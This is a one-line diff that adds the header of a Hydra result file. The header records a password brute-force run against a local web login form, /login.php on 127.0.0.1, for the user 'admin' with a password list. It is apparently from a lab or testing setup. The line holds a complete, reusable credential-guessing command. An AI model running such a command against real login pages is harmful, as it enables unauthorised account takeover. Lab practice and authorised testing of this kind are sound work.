@@ -1,0 +1,1 @@
+# Hydra v9.5 run at 2025-08-06 20:17:24 on 127.0.0.1 http-post-form (hydra -l admin -P passlist.txt -t 4 -o hydra_http_result.txt 127.0.0.1 http-post-form /login.php:username=^USER^&password=^PASS^:Invalid login)
